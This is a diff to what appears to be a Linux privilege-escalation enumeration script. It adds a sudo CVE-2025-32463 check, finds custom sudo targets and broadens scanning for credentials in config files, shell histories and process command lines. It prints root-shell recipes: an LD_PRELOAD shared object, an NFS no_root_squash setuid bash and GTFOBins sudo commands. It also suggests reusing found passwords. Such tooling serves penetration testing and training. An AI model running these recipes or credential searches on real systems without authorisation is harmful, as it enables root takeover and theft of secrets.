@@ -1957,6 +1957,16 @@ ver_lt() {
 # privesc CVE. Whitelisting them outright is how a vulnerable build stays
 # invisible — the same mistake as skipping anything absent from GTFOBins — so
 # the version is actually compared and only an unfixed one is reported.
+# pkg_fixed PACKAGE CVE -> true when the package changelog says the CVE is patched
+pkg_fixed() {
+    local f
+    for f in /usr/share/doc/"$1"/changelog.Debian.gz /usr/share/doc/"$1"/changelog.gz; do
+        [ -r "$f" ] && zcat "$f" 2>/dev/null | grep -q -- "$2" && return 0
+    done
+    command -v rpm >/dev/null 2>&1 && rpm -q --changelog "$1" 2>/dev/null | grep -q -- "$2" && return 0
+    return 1
+}
+
 check_cve_setuid() {
     local b="$1" file="$2" v
     case "$b" in
@@ -1974,7 +1984,17 @@ searchsploit CVE-2021-4034" ;;
         sudo)
             v=$("$file" --version 2>/dev/null | head -1 | grep -oE '[0-9]+\.[0-9]+\.[0-9]+(p[0-9]+)?' | head -1)
             [ -n "$v" ] || return 0
+            # newer flaws first: they hit current distributions
+            if ! ver_lt "$v" "1.9.14" && ver_lt "$v" "1.9.17p1" && ! pkg_fixed sudo CVE-2025-32463; then
+                add_finding HIGH "sudo $v is in the CVE-2025-32463 range (chroot option, 1.9.14 to 1.9.17)" \
+                    "$file
+Any local user can become root through sudo -R with a crafted nsswitch.conf; no sudo rule is needed.
+Fixed in 1.9.17p1. Backports may have patched this build, so check the package version too." \
+                    "$file --version | head -1
+dpkg -l sudo 2>/dev/null || rpm -q sudo 2>/dev/null"
+            fi
             ver_lt "$v" "1.9.5p2" || return 0
+            pkg_fixed sudo CVE-2021-3156 && return 0
             add_finding HIGH "sudo $v is older than the Baron Samedit fix (CVE-2021-3156)" \
                 "$file
 Heap overflow in sudoedit reachable by any local user, no sudo rule needed.
@@ -2225,8 +2245,7 @@ ADMIN_MEMBERS=$(for g in sudo wheel admin docker lxd; do
     [ -n "$m" ] && printf '%s: %s; ' "$g" "$m"
 done)
 reuse_hint() {
-    [ -n "$LOGIN_USERS" ] || return 0
-    printf 'Passwords get reused. Accounts with a login shell: %s' "$LOGIN_USERS"
+    printf 'Passwords get reused. Try it for your own account (%s: su, sudo -l) and for the accounts with a login shell: %s' "$ME" "$LOGIN_USERS"
     [ -n "$ADMIN_MEMBERS" ] && printf '\nAdmin group members: %s' "$ADMIN_MEMBERS"
 }
 
@@ -2487,7 +2506,9 @@ $(is_packaged "$file" || printf 'not owned by any package (placed here by hand)'
 ls -l $file
 $file --help 2>&1 | head -20"
         elif ! is_packaged "$file"; then
-            add_finding MED "Capability $caps on a non-packaged binary: $b" "$file" "getcap $file"
+            add_finding INFO "Capability $caps on a non-packaged binary: $b" \
+                "$file
+Not a capability that leads to root by itself (network or scheduling rights)." "getcap $file"
         fi
     done <<< "$CAP_OUTPUT"
 fi
@@ -2549,7 +2570,9 @@ fi
 # As uid 0 neither of these is news: sudo adds nothing you do not have.
 if [ "$IS_ROOT" -eq 0 ] && [ -n "$SUDO_NP_CMDS" ] && [ "$SUDO_NP_CMDS" != "ALL" ]; then
     add_finding HIGH "Sudo NOPASSWD rules (no password required)" \
-        "$(printf '%s\n' "$SUDO_NP_CMDS" | cap_list 12)" \
+        "$(printf '%s\n' "$SUDO_OUTPUT" | grep -E 'NOPASSWD:' | sed 's/^[[:space:]]*//' | cap_list 12)
+The account in brackets is who the command runs as. Commands without a GTFOBins entry are
+listed here too: read what they do and which files they use." \
         "sudo -l"
 fi
 
@@ -2568,12 +2591,34 @@ echo "$SUDO_OUTPUT" | grep -E '^\s+\(' | while IFS= read -r line; do
     # every absolute path on the rule line can be a separate allowed binary
     for bin_path in $(echo "$line" | tr ',' ' ' | tr -s ' ' '\n' | grep '^/'); do
         b=$(basename "$bin_path")
-        funcs=$(is_sudo_exploitable "$b") || continue
+        rest=${line#*"$bin_path"}; rest=${rest%%,*}; rest=$(printf '%s' "$rest" | sed 's/^[[:space:]]*//; s/[[:space:]]*$//')
+        if ! funcs=$(is_sudo_exploitable "$b"); then
+            case "$b" in
+                sh|bash|rbash|dash|zsh|ksh|fish|csh|tcsh|ash|busybox)
+                    ssev=CRIT; case "${runas%%:*}" in root|ALL|'') ;; *) ssev=HIGH ;; esac
+                    add_finding "$ssev" "sudo runs a shell ($b) as ${runas:-root}$nopass" \
+                        "$(printf '%s' "$line" | sed 's/^[[:space:]]*//')
+A shell is full access to that account. A restricted shell (rbash) is not a security boundary." \
+                        "sudo ${runas:+-u ${runas%%:*} }$bin_path" ;;
+            esac
+            continue
+        fi
+        argnote=""
+        case "$rest" in
+            '""') argnote="
+the rule allows NO arguments (\"\"), so a recipe that needs arguments is refused by sudo" ;;
+            ?*)   argnote="
+the rule fixes the arguments to: $rest
+the recipe below is the generic one; it must fit inside those arguments (a * matches anything, including spaces and ../)" ;;
+        esac
         cmd="sudo $(realize "$(get_sudo_exploit "$b")")"
-        [ -n "$runas" ] && [ "$runas" != "root" ] && cmd="sudo -u ${runas%%:*} $(realize "$(get_sudo_exploit "$b")")"
-        add_finding "$(sev_for_funcs "$funcs")" \
+        case "${runas%%[ :]*}" in ''|root|ALL) ;; *) cmd="sudo -u ${runas%%[ :]*} $(realize "$(get_sudo_exploit "$b")")" ;; esac
+        ssev=$(sev_for_funcs "$funcs")
+        [ "$rest" = '""' ] && ssev=MED
+        case "${runas%%:*}" in root|ALL|'') ;; *) [ "$ssev" = CRIT ] && ssev=HIGH ;; esac
+        add_finding "$ssev" \
             "sudo $b as ${runas:-root}$nopass" \
-            "$bin_path  ($funcs)" \
+            "$bin_path  ($funcs)$argnote" \
             "$cmd"
     done
 done
@@ -2590,6 +2635,64 @@ void _init() { unsetenv(\"LD_PRELOAD\"); setgid(0); setuid(0); system(\"/bin/sh\
 EOF
 gcc -fPIC -shared -o /tmp/pe.so /tmp/pe.c -nostartfiles
 sudo LD_PRELOAD=/tmp/pe.so <any-allowed-binary>"
+fi
+
+# sudo targets that are not in GTFOBins: say what each one is. A custom
+# script or binary behind sudo is usually the intended way up.
+if [ "$IS_ROOT" -eq 0 ] && [ -n "$SUDO_OUTPUT" ]; then
+    SC_N=0
+    printf '%s\n' "$SUDO_OUTPUT" | grep -E '^[[:space:]]+\(' | while IFS= read -r line; do
+        runas=$(echo "$line" | sed -n 's/^[[:space:]]*(\([^)]*\)).*/\1/p')
+        np=""; echo "$line" | grep -q 'NOPASSWD' && np=" [NOPASSWD]"
+        cmds=$(printf '%s\n' "$line" | sed -E 's/^[[:space:]]*\([^)]*\)[[:space:]]*//; s/(NOPASSWD|PASSWD|SETENV|NOSETENV|NOEXEC|EXEC):[[:space:]]*//g')
+        printf '%s\n' "$cmds" | tr ',' '\n' | while IFS= read -r one; do
+            one=$(printf '%s' "$one" | sed 's/^[[:space:]]*//; s/[[:space:]]*$//')
+            st=${one%% *}
+            case "$st" in /*) ;; *) continue ;; esac
+            sb=$(basename "$st")
+            sargs=${one#"$st"}; sargs=$(printf '%s' "$sargs" | sed 's/^[[:space:]]*//')
+            # interpreter + fixed script: the script is the target
+            sscript=""
+            case "$sb" in python*|perl|ruby|bash|sh|php|node|lua)
+                for tk in $sargs; do case "$tk" in /*) [ -f "$tk" ] && { sscript="$tk"; break; } ;; esac; done ;;
+            esac
+            if [ -z "$sscript" ]; then
+                is_sudo_exploitable "$sb" >/dev/null && continue
+                case "$sb" in sh|bash|rbash|dash|zsh|ksh|fish|csh|tcsh|ash|busybox|ALL) continue ;; esac
+            fi
+            tgt=${sscript:-$st}
+            [ -e "$tgt" ] || { add_finding HIGH "sudo target does not exist: $tgt (as ${runas:-root})$np" \
+                "$(printf '%s' "$line" | sed 's/^[[:space:]]*//')
+$(why_writable "$tgt" || printf 'The path is missing. If you can create it, you decide what sudo runs.')" "ls -ld $(dirname "$tgt")"; continue; }
+            tinfo=$(ls -l "$tgt" 2>/dev/null)
+            tkind="binary"
+            thead=$(head -c 2 "$tgt" 2>/dev/null)
+            [ "$thead" = '#!' ] && tkind="script ($(head -1 "$tgt" 2>/dev/null | cut -c1-60))"
+            [ -n "$sscript" ] && tkind="script run by $sb"
+            [ -r "$tgt" ] || tkind="$tkind, not readable by you"
+            tpkg="not from a package"; is_packaged "$tgt" && tpkg="from a package"
+            tbody=""
+            if [ -r "$tgt" ] && grep -Iq . "$tgt" 2>/dev/null; then
+                tbody=$(grep -nE '^[[:space:]]*(import |from [A-Za-z_.]+ import|require|use |source |\. )|system\(|popen|subprocess|os\.(system|popen)|exec[lv]?p?\(|eval|`|\$\(|\$[0-9@*]|\$\{?[A-Za-z_]+\}?|tar |rsync |cp |mv |chown |chmod |ln |curl |wget |\*|open\(|unzip|7z |git |docker |pickle|yaml\.load|input\(|read ' "$tgt" 2>/dev/null \
+                    | grep -vE '^[0-9]+:[[:space:]]*#' | head -14 | cut -c1-150)
+            elif [ -r "$tgt" ]; then
+                tbody=$(elf_notes "$tgt" 2>/dev/null)
+            fi
+            case "${runas%%[ :]*}" in ''|ALL) runas=root ;; esac
+            add_finding HIGH "sudo runs a custom program as ${runas:-root}: $tgt$np" \
+                "$(printf '%s' "$line" | sed 's/^[[:space:]]*//')
+$tinfo
+$tkind; $tpkg${sargs:+
+arguments in the rule: $sargs}${tbody:+
+lines worth reading:
+$(printf '%s\n' "$tbody" | sed 's/^/  /')}
+Not a GTFOBins binary, so the way in is in what it does: files and modules it loads (and whether
+you can write them), commands it calls without a path, and what it does with your arguments
+and environment. Anything it uses that you can write is listed under the root-run files." \
+                "$([ -r "$tgt" ] && printf 'cat %s' "$tgt" || printf 'sudo %s   # unreadable: run it without arguments to see its usage' "$st")
+sudo -l"
+        done
+    done
 fi
 
 # Environment that survives into a sudo command steers the interpreter it runs.
@@ -3095,11 +3198,13 @@ fi
 EXPORTS=$(cat /etc/exports /etc/exports.d/*.exports 2>/dev/null | grep -vE '^[[:space:]]*(#|$)')
 if printf '%s\n' "$EXPORTS" | grep -q "no_root_squash"; then
     SHARE=$(printf '%s\n' "$EXPORTS" | grep "no_root_squash" | awk '{print $1}' | head -1)
-    add_finding CRIT "NFS export with no_root_squash: $SHARE" \
-        "$(printf '%s\n' "$EXPORTS" | grep 'no_root_squash')" \
+    NFS_HOST=$(hostname -I 2>/dev/null | awk '{print $1}'); [ -n "$NFS_HOST" ] || NFS_HOST='<target-ip>'
+    add_finding HIGH "NFS export with no_root_squash: $(printf '%s\n' "$EXPORTS" | grep "no_root_squash" | awk '{print $1}' | tr '\n' ' ')" \
+        "$(printf '%s\n' "$EXPORTS" | grep 'no_root_squash')
+Root on a client that may mount the export stays root on it (needs a machine the export allows)." \
         "# ---- on YOUR attacking box, as root ----
 mkdir -p /mnt/nfs
-mount -o rw,vers=3 $(hostname -I 2>/dev/null | awk '{print $1}'):$SHARE /mnt/nfs
+mount -o rw,vers=3 $NFS_HOST:$SHARE /mnt/nfs
 cp /bin/bash /mnt/nfs/rootbash
 chmod +s /mnt/nfs/rootbash
 # ---- back on the target ----
@@ -3231,7 +3336,7 @@ fi
 # A root-owned file inside a directory you own means a root process (cron
 # job, service, scanner) works in space you control.
 if [ "$IS_ROOT" -eq 0 ]; then
-    MYDIRS=$( { [ -d "$HOME" ] && printf '%s\n' "$HOME"
+    MYDIRS=$( { [ -d "$HOME" ] && [ -O "$HOME" ] && printf '%s\n' "$HOME"
         timeout 10 find / /opt /srv /var /var/www -xdev -mindepth 1 -maxdepth 2 -type d -user "$ME" \
             -not -path '/tmp/*' -not -path '/var/tmp/*' -not -path '/home/*' \
             -not -path '/run/*' -not -path '/dev/*' 2>/dev/null; } | sort -u)
@@ -3342,6 +3447,7 @@ if [ -n "$ROOT_ODD" ]; then
 fi
 
 ROOT_NONSTD=""
+EXTRA_ROOTS=""
 for e in /* /.[!.]*; do
     [ -e "$e" ] || continue
     case "${e#/}" in
@@ -3349,6 +3455,7 @@ for e in /* /.[!.]*; do
         |sbin|snap|srv|sys|tmp|usr|var|cdrom|swapfile|swap.img|initrd.img*|vmlinuz*\
         |bin.usr-is-merged|sbin.usr-is-merged|lib.usr-is-merged|.dockerenv|.autorelabel) continue ;;
     esac
+    [ -d "$e" ] && [ -r "$e" ] && [ ! -L "$e" ] && case "$e" in /nix|/old_root|/lost+found) ;; *) EXTRA_ROOTS="$EXTRA_ROOTS $e" ;; esac
     ROOT_NONSTD="${ROOT_NONSTD}$(ls -ld "$e" 2>/dev/null)
 "
 done
@@ -3408,17 +3515,20 @@ if [ "$IS_ROOT" -eq 0 ]; then
     WRITABLE_CACHE=$(timeout 30 find /etc /opt /var /usr/local /srv /root -writable -type f ! -user "$ME" \
         ! -path "/var/lib/*" ! -path "/var/cache/*" ! -path "/var/log/*" ! -path "/var/tmp/*" \
         2>/dev/null | head -25)
-    [ -n "$WRITABLE_CACHE" ] && add_finding HIGH "Writable files owned by other users" \
-        "$(echo "$WRITABLE_CACHE" | cap_list 10)" ""
+    [ -n "$WRITABLE_CACHE" ] && add_finding MED "Writable files owned by other users" \
+        "$(echo "$WRITABLE_CACHE" | cap_list 10)
+Not tied to a privileged job by this list alone. Files that root runs or reads are reported
+separately with the reason; the rest matters when something privileged consumes them." ""
 fi
 
 # ========================= CREDENTIALS =============================
 # keyword = value, keyword: value, and the quoted forms PHP and arrays use:
 # define('DB_PASSWORD', 'x')  /  'password' => 'x'
-CRED_RE="(password|passwd|pwd|secret|token|api[_-]?key|db_pass(word)?)[\"']?[[:space:]]*([=:][[:space:]]*[^[:space:]#]|(,|=>)[[:space:]]*[\"'][^\"'])|requirepass[[:space:]]+[^[:space:]]|--password[= ][^[:space:]]"
+CRED_KEYS="password|passwd|passphrase|pwd|secret|token|api[_-]?key|[a-z_-]*pass|credential|jwt[_-]?(secret|key)|signing[_-]?key|secret[_-]?key|access[_-]?key|encryption[_-]?key|hash[_-]?salt|auth[_-]?(token|key|pass)"
+CRED_RE="($CRED_KEYS)[\"']?[[:space:]]*([=:][[:space:]]*[^[:space:]#]|(,|=>)[[:space:]]*[\"'][^\"'])|requirepass[[:space:]]+[^[:space:]]|--password[= ][^[:space:]]|[a-z][a-z0-9+.-]*://[^:/@[:space:]\"']+:[^@/[:space:]\"']{3,}@|<[^>/]*(password|passwd|secret)[^>]*>[^<[:space:]]{3,}<|passw(or)?d[[:space:]]+(is|was)[[:space:]:=]+[^[:space:]]|(mysqli?_connect|new mysqli|new PDO|pg_connect|pymysql\.connect|psycopg2\.connect|mysql\.connector\.connect)[[:space:]]*\\([^)]*[\"'][^\"']+[\"']|^[[:space:]]*(createUser|rwcommunity|rocommunity|rwuser)[[:space:]]+[^[:space:]]+|:[[:space:]]*[\"'][A-Za-z0-9_.-]{2,32}:[^\"':[:space:]]{6,}[\"']"
 # NOPASSWD: is sudoers syntax, not a credential — without it every
 # "NOPASSWD:ALL" line matches CRED_RE via the "passwd" substring.
-NOISE_RE='^([0-9]+:)?[[:space:]]*(#|//|\*|;|--)|example|changeme|placeholder|your_|xxxx|\$\{|<%=|REPLACE|NOPASSWD|PASSWD[[:space:]]*:[[:space:]]*(ALL|NONE)'
+NOISE_RE='^([0-9]+:)?[[:space:]]*(#|//|\*|;|--)|[=:][[:space:]]*["'"'"']?(true|false|null|none|disabled|enabled|yes|no|on|off|[0-9]{1,3})["'"'"']?[[:space:];,]*$|[=:][[:space:]]*\$[({]|[=:][[:space:]]*["'"'"']?/[A-Za-z0-9_./-]+["'"'"']?[[:space:];,]*$|example|changeme|placeholder|your_|xxxx|\$\{|<%=|REPLACE|NOPASSWD|PASSWD[[:space:]]*:[[:space:]]*(ALL|NONE)'
 
 for cf in "$HOME/.bash_history" "$HOME/.zsh_history" "$HOME/.mysql_history" \
     "$HOME/.psql_history" "$HOME/.my.cnf" "/etc/shadow.bak" "/etc/passwd.bak" \
@@ -3428,14 +3538,16 @@ for cf in "$HOME/.bash_history" "$HOME/.zsh_history" "$HOME/.mysql_history" \
     if [ -n "$HITS" ]; then
         add_finding HIGH "Credentials in $cf" "$(echo "$HITS" | sed 's/^/  /')" "cat $cf"
     else
-        add_finding INFO "Readable history/secret file: $cf" "" "cat $cf"
+        HL=$(grep -nE '(^|[[:space:]])(sudo|su|ssh|sshpass|mysql|psql|mongo|redis-cli|curl|wget|ftp|scp|openssl|htpasswd|useradd|chpasswd|passwd|export|zip|7z|gpg|docker|kubectl|git clone)[[:space:]]' "$cf" 2>/dev/null | tail -8 | cut -c1-170)
+        add_finding INFO "Readable history/secret file: $cf" "${HL:+$(printf '%s\n' "$HL" | sed 's/^/  /')
+A password typed where a command was expected, or passed as an argument, ends up here.}" "cat $cf"
     fi
 done
 
 # Secrets passed on a command line are readable by every user via /proc.
 PS_CREDS=$(ps -eo user=,args= 2>/dev/null \
-    | grep -iE '(password|passwd|pwd|secret|token|api[_-]?key)=[^[:space:]]|MYSQL_PWD=|PGPASSWORD=|[[:space:]]-p[^[:space:]-]{3,}' \
-    | grep -viE 'gtfo-check|grep -|ps -eo' | head -8)
+    | grep -iE '(password|passwd|pwd|secret|token|api[_-]?key|pass)[=:][^[:space:]]|MYSQL_PWD=|PGPASSWORD=|(mysql|mysqldump|mariadb|sshpass|mongo|mongosh)[^|]*[[:space:]]-p[^[:space:]-]{3,}|[[:space:]]-u[[:space:]]*[^[:space:]:]+:[^[:space:]]{3,}|--(password|pass|token|secret|api-key)[= ][^[:space:]]|[a-z]+://[^:/@[:space:]]+:[^@/[:space:]]{3,}@' \
+    | grep -viE 'gtfo-check|grep -|ps -eo|docker-proxy' | head -8)
 [ -n "$PS_CREDS" ] && add_finding HIGH "Credentials visible in a process command line" \
     "$(printf '%s\n' "$PS_CREDS" | cut -c1-150 | cap_list 8)" \
     "ps -eo user=,args= | grep -iE 'passw|secret|token'"
@@ -3468,19 +3580,28 @@ done
 
 # In source code a keyword followed by "=" is usually a parameter, not a
 # secret, so there only a quoted literal or a password on a command line counts.
-CODE_CRED_RE="(password|passwd|pwd|secret|token|api[_-]?key|db_pass(word)?)[A-Za-z0-9_]*[\"']?[[:space:]]*([=:]|,|=>)[[:space:]]*[\"'][^\"'\$<{ ]{4,}[\"']|^[[:space:]]*(export[[:space:]]+)?[A-Za-z0-9_]*(PASS|PASSWORD|PASSWD|SECRET|TOKEN|APIKEY|API_KEY)[A-Za-z0-9_]*=[^\$[:space:]\"'(][^[:space:]]{3,}|--password[= ][^\$[:space:]]|[[:space:]]-p[\"']?[^[:space:]\$-][^[:space:]]{3,}.*(mysql|dump|sshpass)|(mysql|mysqldump|sshpass)[^|]*[[:space:]]-p[\"']?[^[:space:]\$-][^[:space:]]{3,}"
+CODE_CRED_RE="($CRED_KEYS)[A-Za-z0-9_]*[\"']?[[:space:]]*([=:]|,|=>)[[:space:]]*[\"'][^\"'\$<{ ][^\"'<{ ]{3,}[\"']|[a-z][a-z0-9+.-]*://[^:/@[:space:]\"'\$]+:[^@/[:space:]\"'\$]{3,}@|(mysqli?_connect|new mysqli|new PDO|pg_connect|pymysql\.connect|psycopg2\.connect|mysql\.connector\.connect)[[:space:]]*\\([^)]*[\"'][^\"']+[\"']|passw(or)?d[[:space:]]+(is|was)[[:space:]:=]+[^[:space:]]|(zip|unzip)[^|]* -P[[:space:]]*[^[:space:]\$]{3,}|7z[^|]* -p[^[:space:]\$]{3,}|curl[^|]* (-u|--user)[[:space:]]+[^[:space:]:\$]+:[^[:space:]\$]{3,}|openssl[^|]* (-k|-pass pass:)[[:space:]]*[^[:space:]\$]{3,}|^[[:space:]]*(export[[:space:]]+)?[A-Za-z0-9_]*(PASS|PASSWORD|PASSWD|SECRET|TOKEN|APIKEY|API_KEY)[A-Za-z0-9_]*=[^\$[:space:]\"'(][^[:space:]]{3,}|--password[= ][^\$[:space:]]|(mysql|mysqldump|mariadb|sshpass)[^|]*[[:space:]]-p[\"']?[^[:space:]\$\"'-][^[:space:]]{3,}"
 # config files with real credential values. Newest first, so that the
 # caps cut off stale vendor files rather than the application's own config.
 CRED_FILES=$(
     {
-        timeout 25 find /var/www /opt /srv /home /etc /usr/local /var/backups /mnt /root -maxdepth 6 -type f -readable -size -600k \( \
+        # shellcheck disable=SC2086
+        timeout 25 find /var/www /opt /srv /home /etc /usr/local /var/backups /mnt /root /var/lib $EXTRA_ROOTS -maxdepth 7 -type f -readable -size -600k \( \
             -name '.env' -o -name '.env.*' -o -name '*.env' -o -name 'wp-config.php*' -o -name 'configuration.php*' \
             -o -name 'config*.php*' -o -name 'settings.php' -o -name 'LocalSettings.php' -o -name 'db.php' \
             -o -name 'database.*' -o -name 'settings.py' -o -name 'local_settings.py' -o -name 'appsettings*.json' \
             -o -name 'application*.properties' -o -name 'application*.yml' -o -name '.my.cnf' -o -name '*.cnf' \
             -o -name '.pgpass' -o -name '.netrc' -o -name '.git-credentials' -o -name 'credentials' \
             -o -name 'credentials.*' -o -name 'secrets.*' -o -name '.htpasswd' -o -name 'tomcat-users.xml' \
-            -o -name 'docker-compose*.yml' -o -name '.npmrc' -o -name '.pypirc' -o -name '*.cfg' -o -name '*.ini' \) \
+            -o -name 'docker-compose*.yml' -o -name '.npmrc' -o -name '.pypirc' -o -name '*.cfg' -o -name '*.ini' \
+            -o -name '.env*' -o -name '*.properties' -o -name '*.conf.php' -o -name '*conf*.php' -o -name 'application*.yaml' \
+            -o -name 'hibernate.cfg.xml' -o -name 'context.xml' -o -name 'server.xml' -o -name 'persistence.xml' \
+            -o -name 'db.json' -o -name 'config.py' -o -name 'config.json' -o -name 'config.yml' -o -name 'config.yaml' \
+            -o -name 'config.inc' -o -name 'settings.json' -o -name 'secrets' -o -name '*.secret' -o -name 'wp-config*' \
+            -o -name 'snmpd.conf' -o -name 'snmp.conf' -o -name 'config' -o -name '*.rc' -o -name 'rsyncd.secrets' -o -name 'rsyncd.conf' \
+            -o -name 'smb.conf' -o -name 'ftpusers' -o -name 'vsftpd*.conf' -o -name 'proftpd.conf' -o -name 'pg_hba.conf' \
+            -o -name 'redis.conf' -o -name 'mongod.conf' -o -name 'my.cnf' -o -name 'debian.cnf' -o -name '*.pgpass' -o -name 'auth.json' \) \
+            ! -path '/var/lib/dpkg/*' ! -path '/var/lib/apt/*' ! -path '/var/lib/snapd/*' ! -path '/var/lib/systemd/*' \
             ! -path '*/node_modules/*' ! -path '/etc/ssl/*' ! -path '/etc/alternatives/*' ! -path '*/.git/objects/*' \
             ! -path '*/site-packages/*' ! -path '*/dist-packages/*' ! -path '/usr/local/lib/scan/*' \
             ! -path '*/third_party/*' ! -path '*/vendor/*' ! -path '*/testdata/*' ! -path '*/tests/*' \
@@ -3488,13 +3609,26 @@ CRED_FILES=$(
             ! -name '*.c' ! -name '*.h' ! -name '*.md' ! -name '*.html' ! -name '*.rst' \
             -printf '%T@ %p\n' 2>/dev/null
         # application and maintenance code outside the system directories
-        timeout 20 find /var/www /opt /srv /usr/local/bin /usr/local/sbin /usr/local/etc /etc/default /etc/cron.d /etc/cron.daily \
-            -maxdepth 5 -type f -readable -size -200k \( -name '*.conf' -o -name '*.yml' -o -name '*.yaml' -o -name '*.json' \
+        # shellcheck disable=SC2086
+        timeout 20 find /var/www /opt /srv /usr/local/bin /usr/local/sbin /usr/local/etc /etc/default /etc/cron.d /etc/cron.daily $EXTRA_ROOTS \
+            -maxdepth 7 -type f -readable -size -200k \( -name '*.conf' -o -name '*.yml' -o -name '*.yaml' -o -name '*.json' \
             -o -name '*.xml' -o -name '*.sh' -o -name '*.py' -o -name '*.pl' -o -name '*.php' -o -name '*.rb' \
             -o -name '*.properties' -o -name '*.txt' -o ! -name '*.*' \) \
             ! -path '*/node_modules/*' ! -path '*/site-packages/*' ! -path '*/dist-packages/*' ! -path '*/.git/*' \
             ! -path '*/vendor/*' ! -path '/usr/local/lib/scan/*' -newer /etc/hostname \
             -printf '%T@ %p\n' 2>/dev/null
+        # /etc files changed after the system was installed are the admin's own
+        timeout 15 find /etc -maxdepth 4 -type f -readable -size -200k -newer /etc/os-release \
+            ! -path '/etc/ssl/*' ! -path '/etc/alternatives/*' ! -path '/etc/ca-certificates/*' ! -name '*.pem' ! -name '*.crt' \
+            ! -name 'ld.so.cache' ! -name 'passwd*' ! -name 'group*' ! -name 'shadow*' ! -name 'gshadow*' ! -name 'subuid*' ! -name 'subgid*' \
+            ! -name 'mtab' ! -name 'machine-id' ! -name 'hostname' ! -name 'hosts' ! -name 'resolv.conf' ! -name 'fstab' ! -name 'nsswitch.conf' \
+            ! -path '/etc/pam.d/*' ! -path '/etc/sudoers*' ! -path '/etc/apt/*' ! -path '/etc/systemd/*' ! -path '/etc/polkit-1/*' \
+            -printf '%T@ %p\n' 2>/dev/null | sort -rn | head -150
+        # scripts and configs named on the command lines of running services
+        ps -eo args= 2>/dev/null | tr ' =' '\n\n' | grep '^/' | sort -u | while IFS= read -r pa; do
+            case "$pa" in /usr/bin/*|/usr/sbin/*|/bin/*|/sbin/*|/usr/lib/*|/lib/*|/proc/*|/dev/*|/usr/local/lib/scan/*) continue ;; esac
+            [ -f "$pa" ] && [ -r "$pa" ] && [ "$(stat -c %s "$pa" 2>/dev/null || echo 9999999)" -lt 300000 ] && printf '9999999998 %s\n' "$pa"
+        done
         # files that root units load as environment
         # shellcheck disable=SC2046
         for ef in $(grep -rhsiE '^[[:space:]]*EnvironmentFile[[:space:]]*=' /etc/systemd/system /usr/lib/systemd/system 2>/dev/null \
@@ -3509,11 +3643,11 @@ while IFS= read -r envfile; do
     [ -n "$envfile" ] || continue
     grep -Iq . "$envfile" 2>/dev/null || continue
     case "$envfile" in
-        *.py|*.sh|*.pl|*.rb|*.js|*.php|*.bash|*.txt|*.xml|*.json|*.yml|*.yaml) cre="$CODE_CRED_RE" ;;
+        *.py|*.sh|*.pl|*.rb|*.js|*.php|*.bash|*.go|*.java|*.ts|*.erl|*.escript) cre="$CODE_CRED_RE" ;;
         *.*) cre="$CRED_RE" ;;
         *) cre="$CODE_CRED_RE" ;;
     esac
-    case "$envfile" in *wp-config.php*|*config*.php*|*settings.php|*.env|*.env.*) cre="$CRED_RE" ;; esac
+    case "$envfile" in *wp-config*|*config*.php*|*conf*.php|*settings.php|*.env|*.env.*|*/.env*|*.inc) cre="$CRED_RE" ;; esac
     HITS=$(grep -inE "$cre" "$envfile" 2>/dev/null | grep -vEi "$NOISE_RE" | head -4 | cut -c1-180)
     [ -n "$HITS" ] || continue
     if [ "$CRED_N" -ge 12 ]; then
@@ -3522,7 +3656,13 @@ while IFS= read -r envfile; do
         continue
     fi
     CRED_N=$((CRED_N + 1))
-    add_finding HIGH "Credentials in $envfile" "$(echo "$HITS" | sed 's/^/  /')
+    CTX=$(grep -inE "(user(name)?|login|db_?user|db_?name|db_?host|host(name)?|server|account)[\"']?[[:space:]]*([=:]|,|=>)" "$envfile" 2>/dev/null \
+        | grep -vEi "$NOISE_RE" | head -4 | cut -c1-150)
+    CTX_ACC=$(for lu in $LOGIN_USERS $ME; do grep -qw -- "$lu" "$envfile" 2>/dev/null && printf '%s ' "$lu"; done)
+    add_finding HIGH "Credentials in $envfile" "$(echo "$HITS" | sed 's/^/  /')${CTX:+
+with, in the same file:
+$(printf '%s\n' "$CTX" | sed 's/^/  /')}${CTX_ACC:+
+local accounts named in this file: $CTX_ACC}
 $(ls -l "$envfile" 2>/dev/null | awk '{print $1, $3":"$4}')
 $(reuse_hint)" \
         "cat $envfile"
@@ -3565,7 +3705,22 @@ unit_is_root() {
     [ -z "$u" ] || [ "$u" = root ] || [ "$u" = 0 ]
 }
 
-# Emits "PATH<TAB>KIND<TAB>SOURCE"; KIND x = executed, c = decide by looks
+# Sources most likely to be custom come first, so they are followed before any cap.
+l1_priority() {
+    # what root is running right now
+    ps -eo user=,args= 2>/dev/null | awk '$1=="root" || $1=="0" { $1=""; print }' \
+        | grep -vE '^ *\[|gtfo-check|ps -eo|^ *(sudo|su|runuser|setpriv|gosu|sshd:)( |$)' | grep -vF -- "$SELF_NAME" | cut -c1-300 | sort -u \
+        | awk "$ABS_AWK" | awk -F'\t' '{print $1 "\tc\trunning root process:" $2}'
+
+    # commands sudo lets you run
+    if [ -n "$SUDO_OUTPUT" ]; then
+        printf '%s\n' "$SUDO_OUTPUT" | grep -E '^[[:space:]]+\(' | awk "$ABS_AWK" \
+            | awk -F'\t' '{gsub(/^[ \t]+/, "", $2); print $1 "\tc\tsudo rule: " $2}'
+    fi
+}
+
+# Emits "PATH<TAB>KIND<TAB>SOURCE"; KIND x = executed, c = decide by looks,
+# f = configuration file (checked for write access, not followed)
 l1_targets() {
     local nonroot f d line
     # systemd units that run as root: Exec* commands and EnvironmentFile
@@ -3573,7 +3728,7 @@ l1_targets() {
     nonroot=$(grep -rlsiE '^[[:space:]]*User[[:space:]]*=' $UNIT_DIRS 2>/dev/null | while IFS= read -r f; do
         unit_is_root "$f" || printf '%s:\n' "$f"; done)
     # shellcheck disable=SC2086
-    grep -rHsiE '^[[:space:]]*(Exec[A-Za-z]+|EnvironmentFile)[[:space:]]*=' $UNIT_DIRS 2>/dev/null \
+    grep -rHsiE '^[[:space:]]*(Exec[A-Za-z]+|EnvironmentFile|Path[A-Za-z]+|DirectoryNotEmpty)[[:space:]]*=' $UNIT_DIRS 2>/dev/null \
         | { if [ -n "$nonroot" ]; then grep -vF -- "$nonroot"; else cat; fi; } \
         | awk '{
             i = index($0, ":"); f = substr($0, 1, i - 1); rest = substr($0, i + 1)
@@ -3582,7 +3737,7 @@ l1_targets() {
             for (k = 1; k <= n; k++) {
                 t = a[k]; sub(/^[-+!@:|]+/, "", t)
                 if (t == "") continue
-                if (t ~ /^\//) print t "\t" (first || key ~ /^Environment/ ? "x" : "c") "\tsystemd unit " f " (" key ")"
+                if (t ~ /^\//) print t "\t" (key ~ /^(Path|Directory)/ ? "c" : (first || key ~ /^Environment/ ? "x" : "c")) "\tsystemd unit " f " (" key ")"
                 first = 0
             }
         }'
